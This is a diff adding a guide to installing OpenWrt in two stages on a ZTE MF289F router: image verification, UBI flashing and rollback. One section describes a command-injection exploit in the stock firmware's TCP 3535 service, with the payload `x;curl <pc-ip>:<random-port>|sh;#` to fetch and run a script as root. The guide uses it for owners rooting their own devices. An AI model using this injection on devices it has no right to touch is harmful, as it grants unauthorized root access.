@@ -1,0 +1,178 @@
+# 02: Image Preparation & Two-Stage OpenWrt Installation
+
+For an automated end-to-end run with the same checks, use [mf289f-flasher](../flasher/README.md) via either the browser Web UI with `./mf289f-flasher` or the consolidated guided CLI with `./mf289f-flasher wizard`. This guide documents the full underlying procedure and standalone scripts.
+
+## 1. Choosing the OpenWrt version
+
+- OpenWrt 25.12.6 on Linux 6.12 with apk: current default in mf289f-flasher and live-tested on MF289F Ver.A(T2). When building custom images with mf289f-flasher, it automatically passes `diff_packages=true` so 25.12's native apk package set resolves cleanly, and enables both wifi-device and wifi-iface in first-boot Wi-Fi defaults.
+- OpenWrt 24.10.8 build r29233-443ec4032a on Linux 6.6.144 with opkg: verified conservative fallback on Ver.A(T2) with kmod-ath10k-ct, ath10k-firmware-qca4019-ct, native board-2.bin calibration for both 2.4 GHz at `bmi-board-id=20` and 5 GHz at `bmi-board-id=21`, and Snapdragon X24 QMI, MBIM, and NCM support on USB ID 19d2:1432. Earlier 25.12.x builds had upstream ath10k_ahb reports on ipq40xx in OpenWrt GitHub issues #22793 and #27032, so 24.10.8 remains selectable in mf289f-flasher if you prefer Linux 6.6.
+
+## 2. Prepare both OpenWrt images
+
+You need two verified images on your PC before touching the router.
+
+### A. Stage 1 image: official unmodified initramfs
+
+Download the official unmodified release image from [downloads.openwrt.org](https://downloads.openwrt.org/releases/25.12.6/targets/ipq40xx/generic/) (or the [24.10.8 fallback directory](https://downloads.openwrt.org/releases/24.10.8/targets/ipq40xx/generic/)):
+
+- openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or the 24.10.8 equivalent)
+
+Verify its SHA-256 against upstream sha256sums, then check U-Boot 2012.07 compatibility locally. Both [scripts/verify_initramfs.sh](../scripts/verify_initramfs.sh) and `mf289f-flasher verify-initramfs` reject sha256 hash nodes and any external FIT ramdisk-1 overlay:
+
+```bash
+./scripts/verify_initramfs.sh openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb
+```
+
+> [!IMPORTANT]
+> Do not patch a custom FIT ramdisk-1 into initramfs-zImage.itb to pre-enable Wi-Fi in Stage 1. DE B08 U-Boot 2012.07's `ft_board_setup()` stack overwrites the tail bytes of small appended ramdisk-1 overlays, as detailed in [04-pitfalls-and-lessons-learned.md](04-pitfalls-and-lessons-learned.md). Use the unmodified official initramfs-zImage.itb and connect over the Ethernet LAN port for Stage 2, or compile a dedicated Buildroot initramfs without ramdisk-1.
+
+If your PC has no Ethernet port for Stage 2, you can build an optional temporary Wi-Fi setup initramfs from official OpenWrt sources via [.github/workflows/build-wifi-initramfs.yml](../.github/workflows/build-wifi-initramfs.yml) and [scripts/prepare_initramfs_wifi_files.sh](../scripts/prepare_initramfs_wifi_files.sh). Because the setup scripts are compiled directly into the kernel's embedded initramfs rather than appended as FIT ramdisk-1, the resulting .itb passes strict verification and can be selected directly in Web UI Step 1A or via `./mf289f-flasher wizard --initramfs <path-to-itb>`.
+
+### B. Stage 2 image: custom squashfs-sysupgrade.bin
+
+Use the [OpenWrt Firmware Selector](https://firmware-selector.openwrt.org/?version=25.12.6&target=ipq40xx%2Fgeneric&id=zte_mf289f) (or [24.10.8](https://firmware-selector.openwrt.org/?version=24.10.8&target=ipq40xx%2Fgeneric&id=zte_mf289f)) or [mf289f-flasher](../flasher/README.md) to build a custom squashfs-sysupgrade.bin with:
+
+1. Packages:
+   - For **OpenWrt 25.12.6** (default, apk): keep the pre-populated default MF289F packages in Customize installed packages and append [templates/openwrt-25.12-addon-packages.txt](../templates/openwrt-25.12-addon-packages.txt). Do not paste the older 24.10.8 opkg list onto 25.12.
+   - For **OpenWrt 24.10.8** (fallback, opkg): paste the complete profile from [templates/openwrt-24.10.8-packages.txt](../templates/openwrt-24.10.8-packages.txt).
+   Both profiles add LuCI SSL, owut, QMI/MBIM/NCM modem protocols, sms-tool, ubi-utils, Watchcat, picocom, usbutils, curl, and nano, leaving plenty of headroom inside the 29 MiB mtd17 partition.
+2. First-boot script from [templates/99-asu-defaults.sh](../templates/99-asu-defaults.sh):
+   - Replace "CHANGE-ME-STRONG-WPA2-KEY", country code, timezone, and SSIDs before building.
+   - Prevents the ipq40xx first-boot Wi-Fi race where ath10k probes via `/etc/hotplug.d/ieee80211/10-wifi-detect` after uci-defaults finishes. The locked helper `/usr/sbin/mf289f-apply-wifi-defaults` runs from uci-defaults, hotplug 20-mf289f-wifi-defaults, and `/etc/rc.local`, and only modifies untouched default AP sections where `ssid='OpenWrt'` and `disabled='1'`.
+
+Verify your custom sysupgrade.bin offline before copying it to the router:
+
+```bash
+python3 ./scripts/verify_sysupgrade.py openwrt-25.12.6-*-ipq40xx-generic-zte_mf289f-squashfs-sysupgrade.bin
+```
+
+Confirm all checks report "[OK]":
+
+- `BOARD=zte_mf289f`
+- FIT hashes: crc32 and sha1 only, with no sha256
+- Load and Entry: 0x80208000
+- Default Config: `config@ap.dk04.1-c1`
+- SquashFS magic "hsqs"
+- At least 10 MiB free headroom in mtd17
+- 99-asu-defaults present and passes `sh -n`
+
+## 3. Why a two-stage installation is required
+
+Direct single-stage flashing from stock Linux 3.14.77 hits two hard constraints:
+
+1. Stock Linux 3.14.77 gluebi locks ubi_rootfs with "EBUSY": even after pivot_root into tmpfs and a clean non-lazy `umount /mnt`, stock gluebi retains an exclusive kernel reference on ubi_rootfs, so `ubirmvol /dev/ubi0 -N ubi_rootfs` fails with "Device or resource busy".
+2. OpenWrt requires volume 1 to be named "rootfs", not "ubi_rootfs": OpenWrt's DTS passes `root=/dev/ubiblock0_1` and its ubiblock auto-attach logic specifically looks for "rootfs".
+
+Booting OpenWrt initramfs in Stage 1 avoids gluebi completely so OpenWrt's own ubirmvol and `sysupgrade -n` can perform the clean NAND flash in Stage 2.
+
+## 4. Stage 1: boot OpenWrt initramfs via ubi0_0
+
+For serial recovery or other regional firmware variants, use the standard 3.3 V UART and TFTP procedure at [openwrt.org/toh/zte/mf289f](https://openwrt.org/toh/zte/mf289f).
+
+### Prerequisites
+
+- A PC connected to the stock router over LAN or Wi-Fi. The Go app opens root access automatically; an already open root shell is only an advanced alternative.
+- Completed, verified mtd0 to mtd19 backup with Secure Boot confirmed off, meaning 0xd00dfeed appears at offset 0x00 of the stock kernel; see [01-hardware-mtd-and-backup.md](01-hardware-mtd-and-backup.md).
+- Locally verified openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or 24.10.8 fallback).
+
+### Automatic stock root access on DE B08
+
+The flasher and [scripts/mf289f_root.py](../scripts/mf289f_root.py) obtain root access automatically on stock Vodafone DE B08:
+
+1. A read-only 0xe6 request to TCP 3535 reads cr_version and requires exactly "CR_VDFDEMF289FV1.0.0B08" before any command is injected.
+2. The 0xd1 handler inserts its message unfiltered into `dd if=/dev/mtd6 of=/var/dump.bin bs=<message> count=1`. The payload starts with invalid `bs=x`, so dd aborts before opening flash or creating a dump file.
+3. The actual payload is `x;curl <pc-ip>:<random-port>|sh;#`. The semicolon runs curl after the failed dd, and `#` comments out the appended `count=1`. Requests are exactly 2049 bytes and responses exactly 1025 bytes. The implementation checks the response opcode, status, and the 80-byte command-buffer limit.
+4. The downloaded temporary script runs the requested command as root and returns combined output with a random exit-status trailer over a short-lived HTTP listener. Binary size, MD5, and SHA-256 are checked. The listener closes afterward, and nothing is installed persistently on the router.
+
+For Stage 1, the same root transport invokes the normal relay wrapper. It downloads the verified script and image into /tmp, checks both MD5 values again, and runs the flash script with output redirected to a local RAM log. A network or output-pipe failure therefore cannot interrupt the actual UBI write or rollback.
+
+### Steps for updating only ubi0_0 with RAM rollback
+
+1. Compute the expected MD5 of your verified initramfs image on your PC:
+   ```bash
+   md5sum openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb
+   ```
+2. Transfer [scripts/router_stage1_initramfs.sh](../scripts/router_stage1_initramfs.sh) and your verified initramfs image into `/tmp` on the router. Because stock Vodafone DE B08 has no SSH server and [scripts/mf289f_root.py](../scripts/mf289f_root.py) executes commands rather than pushing files directly, serve both files briefly over HTTP from your PC and pull them with `curl` on the router:
+   ```bash
+   # In Terminal 1 on your PC (from a folder containing router_stage1_initramfs.sh and the .itb file):
+   python3 -m http.server 8000 --bind <PC_LAN_IP>
+   ```
+   ```bash
+   # In Terminal 2 on your PC (replace <PC_LAN_IP> with e.g. 192.168.0.2 and adjust the .itb filename):
+   ./scripts/mf289f_root.py \
+     'curl -fsSL http://<PC_LAN_IP>:8000/router_stage1_initramfs.sh -o /tmp/router_stage1_initramfs.sh && \
+      curl -fsSL http://<PC_LAN_IP>:8000/openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb -o /tmp/openwrt-initramfs.itb && \
+      chmod 755 /tmp/router_stage1_initramfs.sh && \
+      md5sum /tmp/router_stage1_initramfs.sh /tmp/openwrt-initramfs.itb'
+   ```
+   Verify both MD5 digests match your PC, then press `Ctrl+C` in Terminal 1 to stop the temporary HTTP server.
+3. Run the read-only preflight on the router first:
+   ```bash
+   # Via mf289f_root.py (or run the inner `sh ...` command directly in an open root shell):
+   ./scripts/mf289f_root.py \
+     'sh /tmp/router_stage1_initramfs.sh --preflight --md5 <EXPECTED_MD5> /tmp/openwrt-initramfs.itb'
+   ```
+   Confirm "PREFLIGHT_OK" before continuing. It checks that mtd9 is "0:ART", mtd10 is "mac", mtd17 is "rootfs" with size 0x01d00000, ubi0_0 is "kernel", ubi0_1 is "ubi_rootfs", `bad_peb_count` is readable (if > 0, it prints a warning while still allowing you to continue as long as free UBI LEBs are sufficient), mtdblock20 is idle, and free UBI LEBs, free /tmp RAM, FIT magic 0xd00dfeed, and exact file MD5 all pass.
+4. Execute Stage 1 to write only ubi0_0 while leaving ubi0_1 and all other MTDs untouched. Redirect output to a local `/tmp` log first so a transient network drop cannot send SIGPIPE to `ubiupdatevol` or the rollback handler:
+   ```bash
+   # Via mf289f_root.py (SIGPIPE-safe local RAM log):
+   ./scripts/mf289f_root.py --timeout 300 \
+     'sh /tmp/router_stage1_initramfs.sh --execute --md5 <EXPECTED_MD5> /tmp/openwrt-initramfs.itb > /tmp/stage1.log 2>&1; rc=$?; cat /tmp/stage1.log; exit $rc'
+   ```
+   The script backs up stock ubi0_0 into `/tmp/stock_kernel_backup.bin`, resizes ubi0_0 to fit initramfs at roughly 60 LEBs, writes via ubiupdatevol with up to 3 attempts, and verifies `upd_marker=0`, `corrupted=0`, and exact read-back MD5. If verification fails, it restores `/tmp/stock_kernel_backup.bin` automatically before any reboot.
+5. Only after seeing "STAGE1_VERIFIED_OK", reboot manually:
+   ```bash
+   # Via mf289f_root.py (or run `sync && reboot` directly in an open root shell):
+   ./scripts/mf289f_root.py 'sync && (sleep 1; reboot) </dev/null >/dev/null 2>&1 &'
+   ```
+
+Wait 60 to 90 seconds after reboot. Power and Network LEDs will stay solid while the Wi-Fi LED stays off. That is normal for official initramfs.
+
+## 5. Stage 2: permanent OpenWrt flash over LAN Ethernet
+
+1. Connect your PC directly to the MF289F LAN Ethernet port, not the WAN port. Your PC gets a 192.168.1.x IP via DHCP, or you can set static 192.168.1.50/24. If 192.168.1.1 does not respond, move the cable to the other Ethernet port on the back of the router. If you flashed the optional Buildroot Wi-Fi setup initramfs, connect to its temporary setup SSID instead to reach the same 192.168.1.1 address.
+2. Connect over SSH with no password initially:
+   ```bash
+   ssh root@192.168.1.1
+   ```
+3. Run a quick read-only hardware check:
+   ```sh
+   uname -a
+   cat /etc/openwrt_release
+   dmesg | grep -E 'ath10k|qmi_wwan|19d2'
+   ls -l /dev/cdc-wdm0 /dev/ttyUSB*
+   ubinfo -a
+   ```
+4. Upload your verified squashfs-sysupgrade.bin to /tmp:
+   ```bash
+   scp -O openwrt-25.12.6-*-ipq40xx-generic-zte_mf289f-squashfs-sysupgrade.bin \
+     root@192.168.1.1:/tmp/openwrt-sysupgrade.bin
+   ```
+5. Verify the MD5 on the router matches your PC before flashing:
+   ```sh
+   md5sum /tmp/openwrt-sysupgrade.bin
+   ```
+6. Remove stock ubi_rootfs, test the image, and run `sysupgrade -n`:
+   ```sh
+   ubirmvol /dev/ubi0 -N ubi_rootfs
+   ubinfo -a
+   sysupgrade -T /tmp/openwrt-sysupgrade.bin
+   sysupgrade -n /tmp/openwrt-sysupgrade.bin
+   ```
+
+> [!CAUTION]
+> Do not unplug power while sysupgrade is running. Without a 3.3 V UART adapter, interrupting NAND flashing will leave the router unbootable. Wait 60 to 90 seconds until the router reboots automatically.
+
+## 6. Verify permanent installation
+
+After reboot, about 90 seconds later, connect via LAN or your configured Wi-Fi SSIDs and verify:
+
+```sh
+ssh root@192.168.1.1
+ubinfo -a            # ubi0_0=kernel, ubi0_1=rootfs, ubi0_2=rootfs_data (check bad_peb_count)
+df -h /overlay       # ~12 to 13 MiB free on UBIFS /overlay
+wifi status          # radio0 (2.4 GHz) up: true, radio1 (5 GHz) up: true
+ls -l /dev/cdc-wdm0  # Snapdragon X24 QMI control device present
+```
+
+Next step: [03-wifi-lte-and-post-install.md](03-wifi-lte-and-post-install.md).
